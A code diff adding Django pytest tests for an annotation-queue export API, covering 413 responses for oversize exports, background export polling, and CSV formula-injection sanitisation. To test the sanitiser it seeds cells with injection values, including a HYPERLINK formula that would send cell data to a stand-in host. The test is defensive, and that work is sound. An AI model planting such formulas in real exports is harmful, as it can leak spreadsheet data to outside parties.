@@ -20,14 +20,22 @@ from django.db import connection
 from django.test.utils import CaptureQueriesContext, override_settings
 from django.utils import timezone
 from rest_framework import status
+from rest_framework.test import APIClient
 from rest_framework.utils.encoders import JSONEncoder
 
-from model_hub.models.annotation_queues import AnnotationExportJob, QueueItem
+from accounts.models.user import OrgApiKey
+from model_hub.models.annotation_queues import (
+    AnnotationExportJob,
+    AnnotationQueueLabel,
+    QueueItem,
+)
 from model_hub.models.choices import (
     AnnotationExportJobStatus,
     QueueItemSourceType,
     QueueItemStatus,
 )
+from model_hub.models.develop_annotations import AnnotationsLabels
+from model_hub.models.score import Score
 from model_hub.serializers.annotation_queues import (
     QueueExportJobResponseSerializer,
     QueueExportScheduledResponseSerializer,
@@ -254,6 +262,66 @@ def test_scheduled_export_uses_declared_response_serializer(
     }
     contract = QueueExportScheduledResponseSerializer(data=response.json())
     assert contract.is_valid(), contract.errors
+
+
+def _api_key_client(organization, workspace, user):
+    key = OrgApiKey.no_workspace_objects.create(
+        name="queue export key",
+        organization=organization,
+        workspace=workspace,
+        user=user,
+        type="user",
+    )
+    client = APIClient()
+    client.credentials(HTTP_X_API_KEY=key.api_key, HTTP_X_SECRET_KEY=key.secret_key)
+    return client
+
+
+@pytest.mark.django_db(transaction=True)
+@override_settings(ANNOTATION_EXPORT_SYNC_MAX=1)
+@pytest.mark.parametrize("export_format", ["json", "csv"])
+def test_oversize_export_with_an_api_key_answers_413(
+    organization, workspace, user, export_format
+):
+    """Released SDKs would save the body of a 202 as the annotations."""
+    seed = _build_dataset_queue(
+        organization=organization, workspace=workspace, user=user, n_rows=2
+    )
+    with mock.patch("tfc.temporal.drop_in.runner.start_activity_sync") as start:
+        response = _api_key_client(organization, workspace, user).get(
+            EXPORT_URL.format(queue_id=seed["queue"].id)
+            + f"?export_format={export_format}"
+        )
+
+    assert response.status_code == status.HTTP_413_REQUEST_ENTITY_TOO_LARGE
+    body = response.json()
+    assert body["status"] is False
+    assert body["code"] == "export_too_large"
+    assert "more than 1 items" in body["result"]
+    start.assert_not_called()
+    assert not AnnotationExportJob.objects.filter(queue=seed["queue"]).exists()
+
+
+@pytest.mark.django_db(transaction=True)
+@override_settings(ANNOTATION_EXPORT_SYNC_MAX=1)
+def test_an_api_key_can_ask_for_a_background_export(organization, workspace, user):
+    seed = _build_dataset_queue(
+        organization=organization, workspace=workspace, user=user, n_rows=2
+    )
+    client = _api_key_client(organization, workspace, user)
+    with mock.patch(
+        "tfc.temporal.drop_in.runner.start_activity_sync",
+        return_value="export-api-key-workflow",
+    ):
+        response = client.get(
+            EXPORT_URL.format(queue_id=seed["queue"].id) + "?background=true"
+        )
+
+    assert response.status_code == status.HTTP_202_ACCEPTED, response.data
+    job_id = response.json()["job_id"]
+    polled = client.get(JOB_URL.format(queue_id=seed["queue"].id, job_id=job_id))
+    assert polled.status_code == status.HTTP_200_OK, polled.data
+    assert _unwrap(polled.data)["job_id"] == job_id
 
 
 @pytest.mark.django_db(transaction=True)
@@ -1003,3 +1071,168 @@ def test_null_workspace_queue_can_schedule_poll_and_download(
         assert dl_resp.status_code == status.HTTP_200_OK
         assert b"".join(dl_resp.streaming_content) == b'[{"ok":true}]'
         dl_resp.close()
+
+
+@pytest.mark.django_db(transaction=True)
+@override_settings(ANNOTATION_EXPORT_SYNC_MAX=50)
+def test_csv_export_sanitizes_leading_formula_characters(
+    auth_client, api_client, organization, workspace, user
+):
+    """Free-text cells starting with spreadsheet formula characters are prefixed
+    with an apostrophe in both sync and async CSV exports, while UUIDs stay raw.
+    A caller with an API key gets the values as they were entered."""
+    seed = _build_dataset_queue(
+        organization=organization, workspace=workspace, user=user, n_rows=1
+    )
+    queue = seed["queue"]
+    row = seed["rows"][0]
+    item = QueueItem.objects.get(queue=queue, dataset_row=row)
+    item.review_notes = "-cmd"
+    item.save(update_fields=["review_notes"])
+
+    original_name = user.name
+    user.name = "=Alice"
+    user.save(update_fields=["name"])
+
+    try:
+        label_name = "@SUM(1)"
+        text_label = AnnotationsLabels.objects.create(
+            name=label_name,
+            type="text",
+            settings={},
+            organization=organization,
+            workspace=workspace,
+        )
+        AnnotationQueueLabel.objects.create(queue=queue, label=text_label, order=1)
+
+        text_value = '=HYPERLINK("https://example.test/?x="&R2,"Open")'
+        notes_value = "+SUM(1,1)"
+        Score.objects.create(
+            organization=organization,
+            workspace=workspace,
+            queue_item=item,
+            dataset_row=row,
+            source_type=QueueItemSourceType.DATASET_ROW.value,
+            label=text_label,
+            annotator=user,
+            score_source="human",
+            value={"text": text_value},
+            notes=notes_value,
+        )
+
+        resp = auth_client.get(
+            EXPORT_URL.format(queue_id=queue.id) + "?export_format=csv"
+        )
+        assert resp.status_code == status.HTTP_200_OK
+        sync_body = resp.content.decode("utf-8")
+
+        parsed = list(csv.reader(io.StringIO(sync_body)))
+        header = parsed[0]
+        data_row = parsed[1]
+        by_col = dict(zip(header, data_row, strict=True))
+
+        assert by_col["label_name"] == f"'{label_name}"
+        assert by_col["value"] == f"'{text_value}"
+        assert by_col["notes"] == f"'{notes_value}"
+        assert by_col["annotator_name"] == "'=Alice"
+        assert by_col["review_notes"] == "'-cmd"
+        assert by_col["source_id"] == str(row.id)
+        for cell in data_row:
+            assert not cell.startswith(("=", "+", "@"))
+
+        job = _make_job(queue, organization, workspace, user, "csv")
+        async_body, _count, _size = _render_text(job)
+        assert async_body == sync_body
+
+        OrgApiKey.objects.create(
+            organization=organization,
+            user=user,
+            type="user",
+            name="Export script",
+            api_key="queue-export-key",
+            secret_key="queue-export-secret",
+        )
+        api_client.credentials(
+            HTTP_X_API_KEY="queue-export-key", HTTP_X_SECRET_KEY="queue-export-secret"
+        )
+        key_resp = api_client.get(
+            EXPORT_URL.format(queue_id=queue.id) + "?export_format=csv"
+        )
+        assert key_resp.status_code == status.HTTP_200_OK
+        exact = next(
+            csv.DictReader(io.StringIO(key_resp.content.decode("utf-8"), newline=""))
+        )
+        assert exact["label_name"] == label_name
+        assert exact["value"] == text_value
+        assert exact["notes"] == notes_value
+        assert exact["annotator_name"] == "=Alice"
+        assert exact["review_notes"] == "-cmd"
+
+        # Background CSV export for API-key callers passes sanitize=False so the
+        # background bytes match the direct download byte-for-byte.
+        with (
+            override_settings(ANNOTATION_EXPORT_SYNC_MAX=0),
+            mock.patch(
+                "tfc.temporal.drop_in.runner.start_activity_sync",
+                return_value="wf-bg-api-key",
+            ) as start_act,
+        ):
+            bg_resp = api_client.get(
+                EXPORT_URL.format(queue_id=queue.id)
+                + "?export_format=csv&background=true"
+            )
+        assert bg_resp.status_code == status.HTTP_202_ACCEPTED
+        assert start_act.call_args.kwargs["kwargs"]["sanitize"] is False
+        bg_job = AnnotationExportJob.objects.get(
+            id=start_act.call_args.kwargs["kwargs"]["job_id"]
+        )
+        fileobj, _bg_count, _bg_size = render_export(bg_job, sanitize=False)
+        try:
+            bg_body = fileobj.read().decode("utf-8")
+        finally:
+            fileobj.close()
+        assert bg_body == key_resp.content.decode("utf-8")
+    finally:
+        user.name = original_name
+        user.save(update_fields=["name"])
+
+
+@pytest.mark.django_db(transaction=True)
+@override_settings(ANNOTATION_EXPORT_SYNC_MAX=50)
+def test_csv_export_keeps_numeric_scores_unescaped(
+    auth_client, organization, workspace, user
+):
+    """Negative numeric scores stay plain numbers without a leading apostrophe."""
+    seed = _build_dataset_queue(
+        organization=organization, workspace=workspace, user=user, n_rows=1
+    )
+    queue = seed["queue"]
+    row = seed["rows"][0]
+    item = QueueItem.objects.get(queue=queue, dataset_row=row)
+
+    numeric_label = AnnotationsLabels.objects.create(
+        name="score_num",
+        type="numeric",
+        settings={"min": 0, "max": 10, "step_size": 1, "display_type": "slider"},
+        organization=organization,
+        workspace=workspace,
+    )
+    AnnotationQueueLabel.objects.create(queue=queue, label=numeric_label, order=1)
+
+    Score.objects.create(
+        organization=organization,
+        workspace=workspace,
+        queue_item=item,
+        dataset_row=row,
+        source_type=QueueItemSourceType.DATASET_ROW.value,
+        label=numeric_label,
+        annotator=user,
+        score_source="human",
+        value={"value": -1},
+    )
+
+    resp = auth_client.get(EXPORT_URL.format(queue_id=queue.id) + "?export_format=csv")
+    assert resp.status_code == status.HTTP_200_OK
+    parsed = list(csv.reader(io.StringIO(resp.content.decode("utf-8"))))
+    by_col = dict(zip(parsed[0], parsed[1], strict=True))
+    assert by_col["value"] == "-1"
